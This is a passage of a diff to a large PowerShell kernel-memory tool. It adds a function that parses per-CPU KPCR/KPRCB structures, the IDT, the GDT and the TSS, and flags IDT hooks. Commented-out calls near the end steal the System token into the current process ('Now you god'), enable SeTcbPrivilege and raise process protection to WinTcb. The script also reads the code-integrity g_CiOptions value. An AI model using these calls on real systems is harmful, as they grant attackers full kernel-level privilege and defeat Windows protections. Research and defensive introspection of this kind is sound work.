+        $idleThread     = [BitConverter]::ToInt64($prcbBytes, 0x18)
+        $nestingLevel   = $prcbBytes[0x20]
+        $procNumber     = [BitConverter]::ToUInt32($prcbBytes, 0x24)
+        $rspBase        = [BitConverter]::ToUInt64($prcbBytes, 0x28)
+        $cpuType        = [int]$prcbBytes[0x40]
+        $cpuId          = [int]$prcbBytes[0x41]
+        $cpuStep        = [BitConverter]::ToUInt16($prcbBytes, 0x42)
+        $cpuStepping    = $prcbBytes[0x42]
+        $cpuModel       = $prcbBytes[0x43]
+        $mhz            = [BitConverter]::ToUInt32($prcbBytes, 0x44)
+        $prcbMinorVer   = [BitConverter]::ToUInt16($prcbBytes, 0x88)
+        $prcbMajorVer   = [BitConverter]::ToUInt16($prcbBytes, 0x8A)
+        $buildType      = $prcbBytes[0x8C]
+        $cpuVendor      = $prcbBytes[0x8D]
+        $tscFrequency   = [BitConverter]::ToUInt64($prcbBytes, 0x90)
+        $coresPerPhys   = [BitConverter]::ToUInt32($prcbBytes, 0x98)
+        $logicalPerCore = [BitConverter]::ToUInt32($prcbBytes, 0x9C)
+        $parentNode     = [BitConverter]::ToInt64($prcbBytes, 0xC0)
+        $groupSetMember = [BitConverter]::ToUInt64($prcbBytes, 0xC8)
+        $group          = $prcbBytes[0xD0]
+        $initialApicId  = [BitConverter]::ToUInt32($prcbBytes, 0xD4)
+
+        # Vendor string (13 bytes at KPRCB+0x8590)
+        $vendorStr = ''
+        if ($prcbBytes.Length -ge (0x8590 + 13)) {
+            $vendorStr = [System.Text.Encoding]::ASCII.GetString($prcbBytes, 0x8590, 13).TrimEnd([char]0)
+        }
+
+        # Timing counters
+        $keSystemCalls     = 0
+        $keContextSwitches = 0
+        $interruptCount    = 0
+        $kernelTime        = 0
+        $userTime          = 0
+        $dpcTime           = 0
+        $interruptTime     = 0
+        if ($prcbBytes.Length -ge 0x7E94) {
+            $keSystemCalls     = [BitConverter]::ToUInt32($prcbBytes, 0x2D38)
+            $keContextSwitches = [BitConverter]::ToUInt32($prcbBytes, 0x2D3C)
+            $interruptCount    = [BitConverter]::ToUInt32($prcbBytes, 0x7E80)
+            $kernelTime        = [BitConverter]::ToUInt32($prcbBytes, 0x7E84)
+            $userTime          = [BitConverter]::ToUInt32($prcbBytes, 0x7E88)
+            $dpcTime           = [BitConverter]::ToUInt32($prcbBytes, 0x7E8C)
+            $interruptTime     = [BitConverter]::ToUInt32($prcbBytes, 0x7E90)
+        }
+
+        # FeatureBits (8 bytes at KPRCB+0x85A0)
+        $featureBits = [UInt64]0
+        if ($prcbBytes.Length -ge (0x85A0 + 8)) {
+            $featureBits = [BitConverter]::ToUInt64($prcbBytes, 0x85A0)
+        } else {
+            $fbBytes = Read-KernelSafe -Handle $Handle -VA ($kpcrVA + 0x180 + 0x85A0) -Size 8
+            if ($fbBytes) { $featureBits = [BitConverter]::ToUInt64($fbBytes, 0) }
+        }
+
+        # Resolve CurrentThread -> module name
+        $currentThreadModule = ''
+        if ($currentThread -ne 0) {
+            try {
+                $mod = Resolve-VaToModule -Handle $Handle -VA $currentThread
+                if ($mod) { $currentThreadModule = $mod.Module }
+            } catch {}
+        }
+
+        # CpuVendor enum
+        $cpuVendorName = switch ($cpuVendor) {
+            0 { 'Unknown' }
+            1 { 'AMD' }
+            2 { 'Intel' }
+            3 { 'Cyrix' }
+            default { "Vendor_$cpuVendor" }
+        }
+
+        # BuildType
+        $buildTypeName = switch ($buildType) {
+            0 { 'Free (Release)' }
+            1 { 'Checked (Debug)' }
+            default { "Type_$buildType" }
+        }
+
+        # -- Build result object ---------------------------------------
+        $info = [PSCustomObject]@{
+            # -- KPCR header --
+            Processor        = $core
+            KpcrAddress      = '0x' + $kpcrVA.ToString('X16')
+            SelfPtr          = '0x' + $selfPtr.ToString('X16')
+            SelfPtrValid     = $selfValid
+            GdtBase          = '0x' + $gdtBase.ToString('X16')
+            IdtBase          = '0x' + $idtBase.ToString('X16')
+            TssBase          = '0x' + $tssBase.ToString('X16')
+            Irql             = $irql
+            MajorVersion     = $majorVer
+            MinorVersion     = $minorVer
+            StallScaleFactor = $stallScale
+            L2CacheSize      = $l2CacheSize
+            KdVersionBlock   = '0x' + $kdVerBlock.ToString('X16')
+
+            # -- KPRCB core --
+            PrcbAddress      = '0x' + ($kpcrVA + 0x180).ToString('X16')
+            CurrentPrcbPtr   = '0x' + $prcbPtr.ToString('X16')
+            ProcNumber       = $procNumber
+            CurrentThread    = '0x' + $currentThread.ToString('X16')
+            NextThread       = '0x' + $nextThread.ToString('X16')
+            IdleThread       = '0x' + $idleThread.ToString('X16')
+            NestingLevel     = $nestingLevel
+            InterruptRequest = $interruptReq
+            RspBase          = '0x' + $rspBase.ToString('X16')
+            MxCsr            = '0x' + $mxCsr.ToString('X8')
+
+            # -- CPU info --
+            CpuVendor        = $cpuVendorName
+            VendorString     = $vendorStr
+            CpuType          = $cpuType
+            CpuID            = $cpuId
+            CpuStep          = '0x' + $cpuStep.ToString('X4')
+            CpuModel         = $cpuModel
+            CpuStepping      = $cpuStepping
+            MHz              = $mhz
+            TscFrequency     = $tscFrequency
+            CoresPerPhysical = $coresPerPhys
+            LogicalPerCore   = $logicalPerCore
+            InitialApicId    = $initialApicId
+            FeatureBits      = '0x' + $featureBits.ToString('X16')
+
+            # -- Topology --
+            Group            = $group
+            GroupSetMember    = '0x' + $groupSetMember.ToString('X16')
+            ParentNode       = '0x' + $parentNode.ToString('X16')
+
+            # -- Version --
+            PrcbMajorVersion = $prcbMajorVer
+            PrcbMinorVersion = $prcbMinorVer
+            BuildType        = $buildTypeName
+
+            # -- Counters --
+            KeSystemCalls     = $keSystemCalls
+            KeContextSwitches = $keContextSwitches
+            InterruptCount    = $interruptCount
+            KernelTime        = $kernelTime
+            UserTime          = $userTime
+            DpcTime           = $dpcTime
+            InterruptTime     = $interruptTime
+        }
+
+        if (-not $selfValid) {
+            Write-Warning "Core $core : SelfPtr mismatch! KPCR.Self=0x$($selfPtr.ToString('X16')) != KpcrVA=0x$($kpcrVA.ToString('X16'))"
+        }
+
+        # -- Step 4: Parse IDT (optional) ------------------------------
+        if ($IncludeIDT -and $idtBase -ne 0) {
+            $idtSize  = 256 * 0x10  # 256 entries x 16 bytes = 4096
+            $idtBytes = Read-KernelSafe -Handle $Handle -VA $idtBase -Size $idtSize
+            if ($idtBytes -and $idtBytes.Length -eq $idtSize) {
+                $idtEntries = @()
+                for ($i = 0; $i -lt 256; $i++) {
+                    $off = $i * 0x10
+
+                    $offsetLow    = [BitConverter]::ToUInt16($idtBytes, $off + 0x00)
+                    $selector     = [BitConverter]::ToUInt16($idtBytes, $off + 0x02)
+                    $attrWord     = [BitConverter]::ToUInt16($idtBytes, $off + 0x04)
+                    $offsetMiddle = [BitConverter]::ToUInt16($idtBytes, $off + 0x06)
+                    $offsetHigh   = [BitConverter]::ToUInt32($idtBytes, $off + 0x08)
+
+                    $istIndex = $attrWord -band 0x7
+                    $gateType = ($attrWord -shr 8) -band 0x1F
+                    $dpl      = ($attrWord -shr 13) -band 0x3
+                    $present  = ($attrWord -shr 15) -band 0x1
+
+                    # Reconstruct full 64-bit ISR address
+                    [UInt64]$isrAddr = ([UInt64]$offsetHigh -shl 32) -bor ([UInt64]$offsetMiddle -shl 16) -bor [UInt64]$offsetLow
+                    # Canonical sign-extension (bit 47 set -> fill bits 48-63)
+                    if ($offsetHigh -band 0x80000000) {
+                        $isrAddr = $isrAddr -bor 0xFFFF000000000000L
+                    }
+
+                    $gateTypeName = switch ($gateType) {
+                        0x05 { 'TaskGate' }
+                        0x0E { 'IntGate' }
+                        0x0F { 'TrapGate' }
+                        default { "Type_0x$($gateType.ToString('X2'))" }
+                    }
+
+                    $isrModule = ''
+                    $hooked = $false
+                    if ($present -and $isrAddr -ne 0) {
+                        try {
+                            $mod = Resolve-VaToModule -Handle $Handle -VA ([Int64]$isrAddr)
+                            if ($mod) {
+                                $isrModule = $mod.Module
+                                if ($isrModule -and $isrModule -notmatch '^ntoskrnl') {
+                                    $hooked = $true
+                                }
+                            }
+                        } catch {}
+                    }
+
+                    $idtEntries += [PSCustomObject]@{
+                        Vector    = $i
+                        VectorHex = '0x' + $i.ToString('X2')
+                        ISR       = '0x' + $isrAddr.ToString('X16')
+                        Selector  = '0x' + $selector.ToString('X4')
+                        GateType  = $gateTypeName
+                        DPL       = $dpl
+                        Present   = [bool]$present
+                        IST       = $istIndex
+                        Module    = $isrModule
+                        Hooked    = $hooked
+                    }
+                }
+                $info | Add-Member -NotePropertyName 'IDT' -NotePropertyValue $idtEntries
+                $info | Add-Member -NotePropertyName 'HookedIDTCount' -NotePropertyValue @($idtEntries | Where-Object Hooked).Count
+            } else {
+                Write-Warning "Core $core : Failed to read IDT at 0x$($idtBase.ToString('X16'))"
+            }
+        }
+
+        # -- Step 5: Parse GDT (optional) — fixed 8-byte stride --------
+        if ($IncludeGDT -and $gdtBase -ne 0) {
+            # Read raw GDT bytes; typical Windows x64 GDT is ~0x70 bytes
+            # Read 0x100 (256) bytes to cover any extended GDT
+            $gdtReadSize = 0x100
+            $gdtBytes = Read-KernelSafe -Handle $Handle -VA $gdtBase -Size $gdtReadSize
+            if ($gdtBytes) {
+                $gdtEntries = @()
+                $off = 0
+                while ($off + 8 -le $gdtBytes.Length) {
+                    $selector = $off  # Selector = byte offset from GDT base
+
+                    # Read lower 8 bytes of the descriptor
+                    $dwordLo = [BitConverter]::ToUInt32($gdtBytes, $off)
+                    $dwordHi = [BitConverter]::ToUInt32($gdtBytes, $off + 4)
+
+                    # Skip null entries (advance by 8)
+                    if ($dwordLo -eq 0 -and $dwordHi -eq 0) {
+                        $off += 8
+                        continue
+                    }
+
+                    # Parse standard 8-byte descriptor fields
+                    # Bytes 0-1: Limit[15:0]       Bytes 2-3: Base[15:0]
+                    # Byte 4: Base[23:16]          Byte 5: Access (Type|S|DPL|P)
+                    # Byte 6: Limit[19:16] | Flags Byte 7: Base[31:24]
+                    $limitLow   = $dwordLo -band 0xFFFF
+                    $baseLow    = ($dwordLo -shr 16) -band 0xFFFF
+                    $baseMid    = $dwordHi -band 0xFF
+                    $accessByte = ($dwordHi -shr 8) -band 0xFF
+                    $limitHi4   = ($dwordHi -shr 16) -band 0x0F
+                    $flagsHi    = ($dwordHi -shr 20) -band 0x0F
+                    $baseHi8    = ($dwordHi -shr 24) -band 0xFF
+
+                    # Access byte breakdown
+                    $segType = $accessByte -band 0x0F
+                    $sFlag   = ($accessByte -shr 4) -band 1   # 1=code/data, 0=system
+                    $dpl     = ($accessByte -shr 5) -band 3
+                    $present = ($accessByte -shr 7) -band 1
+
+                    # Flags nibble
+                    $longMode    = ($flagsHi -shr 1) -band 1
+                    $granularity = ($flagsHi -shr 3) -band 1
+
+                    # 32-bit base from the low descriptor
+                    [UInt64]$base32 = ([UInt64]$baseHi8 -shl 24) -bor ([UInt64]$baseMid -shl 16) -bor [UInt64]$baseLow
+
+                    # Full limit
+                    [UInt32]$fullLimit = ([UInt32]$limitHi4 -shl 16) -bor [UInt32]$limitLow
+                    if ($granularity) { $fullLimit = ($fullLimit -shl 12) -bor 0xFFF }
+
+                    # Detect system descriptor (S=0) — these are 16 bytes in x64
+                    $isSystem = ($sFlag -eq 0)
+                    [UInt64]$fullBase = $base32
+
+                    if ($isSystem -and ($off + 16 -le $gdtBytes.Length)) {
+                        # Upper 8 bytes: Base[63:32] at +8, Reserved at +12
+                        $baseUpper32 = [BitConverter]::ToUInt32($gdtBytes, $off + 8)
+                        $fullBase = ([UInt64]$baseUpper32 -shl 32) -bor $base32
+                    }
+
+                    # Type description
+                    $typeName = if ($sFlag) {
+                        if ($segType -band 8) { 'Code' } else { 'Data' }
+                    } else {
+                        switch ($segType) {
+                            0x02 { 'LDT' }
+                            0x09 { 'TSS64 (Available)' }
+                            0x0B { 'TSS64 (Busy)' }
+                            0x0C { 'CallGate64' }
+                            0x0E { 'IntGate64' }
+                            0x0F { 'TrapGate64' }
+                            default { "Sys_0x$($segType.ToString('X2'))" }
+                        }
+                    }
+
+                    # Windows x64 well-known selector names (KGDT64_*)
+                    $selectorName = switch ($selector) {
+                        0x00 { 'Null' }
+                        0x10 { 'R0_CODE' }
+                        0x18 { 'R0_DATA' }
+                        0x20 { 'R3_CMCODE' }
+                        0x28 { 'R3_DATA' }
+                        0x30 { 'R3_CODE' }
+                        0x40 { 'SYS_TSS' }
+                        0x50 { 'R3_CMTEB' }
+                        default { '' }
+                    }
+
+                    $gdtEntries += [PSCustomObject]@{
+                        Selector    = '0x' + $selector.ToString('X4')
+                        Name        = $selectorName
+                        Base        = '0x' + $fullBase.ToString('X16')
+                        Limit       = '0x' + $fullLimit.ToString('X')
+                        Type        = $typeName
+                        RawType     = '0x' + $segType.ToString('X2')
+                        DPL         = $dpl
+                        Present     = [bool]$present
+                        LongMode    = [bool]$longMode
+                        Granularity = [bool]$granularity
+                        EntrySize   = $(if ($isSystem) { 16 } else { 8 })
+                    }
+
+                    # Advance: 16 bytes for system descriptors, 8 for code/data
+                    if ($isSystem) { $off += 16 } else { $off += 8 }
+                }
+                $info | Add-Member -NotePropertyName 'GDT' -NotePropertyValue $gdtEntries
+            } else {
+                Write-Warning "Core $core : Failed to read GDT at 0x$($gdtBase.ToString('X16'))"
+            }
+        }
+
+        # -- Step 6: Parse TSS64 (optional) — fixed IST offset ---------
+        if ($IncludeTSS -and $tssBase -ne 0) {
+            $tssBytes = Read-KernelSafe -Handle $Handle -VA $tssBase -Size 0x68
+            if ($tssBytes -and $tssBytes.Length -eq 0x68) {
+                # KTSS64 layout:
+                #   +0x00  Reserved    (4 bytes)
+                #   +0x04  RSP0        (8 bytes)
+                #   +0x0C  RSP1        (8 bytes)
+                #   +0x14  RSP2        (8 bytes)
+                #   +0x1C  Reserved    (8 bytes)
+                #   +0x24  IST1        (8 bytes)   <-- was incorrectly read from 0x1C
+                #   +0x2C  IST2        (8 bytes)
+                #   +0x34  IST3        (8 bytes)
+                #   +0x3C  IST4        (8 bytes)
+                #   +0x44  IST5        (8 bytes)
+                #   +0x4C  IST6        (8 bytes)
+                #   +0x54  IST7        (8 bytes)
+                #   +0x5C  Reserved    (8 bytes)
+                #   +0x64  Reserved    (2 bytes)
+                #   +0x66  IoMapBase   (2 bytes)
+
+                $rsp0 = [BitConverter]::ToUInt64($tssBytes, 0x04)
+                $rsp1 = [BitConverter]::ToUInt64($tssBytes, 0x0C)
+                $rsp2 = [BitConverter]::ToUInt64($tssBytes, 0x14)
+
+                # IST1-IST7: 7 entries starting at offset 0x24
+                $ist = [ordered]@{}
+                for ($j = 0; $j -lt 7; $j++) {
+                    $istVal = [BitConverter]::ToUInt64($tssBytes, 0x24 + ($j * 8))
+                    $ist["IST$($j + 1)"] = '0x' + $istVal.ToString('X16')
+                }
+
+                $ioMapBase = [BitConverter]::ToUInt16($tssBytes, 0x66)
+
+                # Flatten IST into individual properties for clean Format-List output
+                $tss = [PSCustomObject]@{
+                    RSP0      = '0x' + $rsp0.ToString('X16')
+                    RSP1      = '0x' + $rsp1.ToString('X16')
+                    RSP2      = '0x' + $rsp2.ToString('X16')
+                    IST1      = $ist['IST1']
+                    IST2      = $ist['IST2']
+                    IST3      = $ist['IST3']
+                    IST4      = $ist['IST4']
+                    IST5      = $ist['IST5']
+                    IST6      = $ist['IST6']
+                    IST7      = $ist['IST7']
+                    IoMapBase = '0x' + $ioMapBase.ToString('X4')
+                }
+                $info | Add-Member -NotePropertyName 'TSS' -NotePropertyValue $tss
+            } else {
+                Write-Warning "Core $core : Failed to read TSS at 0x$($tssBase.ToString('X16'))"
+            }
+        }
+
+        $results += $info
+    }
+
+    if ($results.Count -eq 1) { return $results[0] }
+    return $results
+}
+#endregion
 
 Clear-Host
 Write-Host
@@ -10037,6 +11028,51 @@ try {
     # $cpuid = Invoke-Cpuid -Handle $hFile -FunctionId 0
     # $lstar = (Read-CpuMsr -Handle $hFile -MsrIndex 0xC0000082).Value
     # $gs    = (Read-CpuMsr -Handle $hFile -MsrIndex 0xC0000101).Value
+
+    <#
+    # --- KPCR dump with IDT / GDT / TSS ---
+    $r = Get-KpcrInfo -Handle $hFile -ProcessorIndex 0 -IncludeIDT -IncludeGDT -IncludeTSS
+
+    # Core info
+    Write-Host '=== KPCR / KPRCB ===' -ForegroundColor Cyan
+    $r | Format-List -Property Processor, KpcrAddress, SelfPtr, SelfPtrValid,
+        GdtBase, IdtBase, TssBase, Irql, MajorVersion, MinorVersion,
+        StallScaleFactor, L2CacheSize, KdVersionBlock,
+        PrcbAddress, CurrentPrcbPtr, ProcNumber,
+        CurrentThread, NextThread, IdleThread,
+        NestingLevel, InterruptRequest, RspBase, MxCsr,
+        CpuVendor, VendorString, CpuType, CpuID, CpuStep, CpuModel, CpuStepping,
+        MHz, TscFrequency, CoresPerPhysical, LogicalPerCore, InitialApicId, FeatureBits,
+        Group, GroupSetMember, ParentNode,
+        PrcbMajorVersion, PrcbMinorVersion, BuildType,
+        KeSystemCalls, KeContextSwitches, InterruptCount, KernelTime, UserTime, DpcTime, InterruptTime
+
+    # GDT table
+    if ($r.GDT) {
+        Write-Host '=== GDT ===' -ForegroundColor Cyan
+        $r.GDT | Format-Table Selector, Name, Type, DPL, Present, LongMode, Base, Limit, EntrySize -AutoSize
+    }
+
+    # IDT summary (hooked only, or first 16)
+    if ($r.IDT) {
+        Write-Host "=== IDT === (HookedCount: $($r.HookedIDTCount))" -ForegroundColor Cyan
+        $hooked = @($r.IDT | Where-Object Hooked)
+        if ($hooked.Count -gt 0) {
+            Write-Host '  Hooked vectors:' -ForegroundColor Yellow
+            $hooked | Format-Table VectorHex, ISR, GateType, IST, Module -AutoSize
+        } else {
+            Write-Host '  No hooked IDT entries detected.' -ForegroundColor Green
+            # Show first 32 as sample
+            $r.IDT[0..31] | Format-Table VectorHex, ISR, GateType, DPL, IST -AutoSize
+        }
+    }
+
+    # TSS
+    if ($r.TSS) {
+        Write-Host '=== TSS64 ===' -ForegroundColor Cyan
+        $r.TSS | Format-List
+    }
+    #>
 
     $ntMod  = Get-KernelModuleInfo -Handle $hFile -ModuleName 'ntoskrnl.exe'
     $ntBase = [Int64]$ntMod.ImageBase
@@ -10101,9 +11137,10 @@ try {
        ([BitConverter]::ToInt64($Ret.Bytes, 0)))
     #>
 
-    # Resolve-SymbolRva -FunctionName MiAllocateVirtualMemory
+    # Resolve-SymbolRva  -FunctionName MiAllocateVirtualMemory
     # Resolve-SymbolName -Rva 6781248
-    # Resolve-StructInfo -TypeName "KTHREAD" | Format-Table -AutoSize 
+    # Resolve-StructInfo -TypeName "KTHREAD" | Format-Table -AutoSize
+    # Resolve-StructTree -TypeName "KTHREAD" -MaxDepth 3
 
     # g_CiOptions Value
     $CiBase = Get-KernelModuleList | ? Name -EQ 'ci.dll' | select -ExpandProperty ImageBase
@@ -10288,8 +11325,18 @@ try {
     # Get-ProcessList -Handle $hFile -Source CsrList | select -ExpandProperty Processes
     # Get-EprocessInfo -Handle $hFile -ProcessId $PID
 
+    # >>>>>>>>>> 
+
+    # Now you god. System Token, System/TI Token Hijack
     # Set-ProcessToken -Handle $hFile -SourcePid 4 -TargetPid $PID
+
+    # Set SeTcbPrivilege for current Process
+    # Set-ProcessPrivileges -Handle $hFile -ProcessId $PID -Action Enable -PrivilegeName "SeTcbPrivilege" | Format-Table -AutoSize
+
+    # Set WinTcb, PP, to open System Process
     # Set-ProcessProtection -Handle $hFile -ProcessId $PID -Signer WinTcb -Type PP
+
+    # <<<<<<<<<<
 
     # Get Thread Info For Specific Process
     # Get-ThreadInfo -Handle $hFile -ProcessID $PID -Format
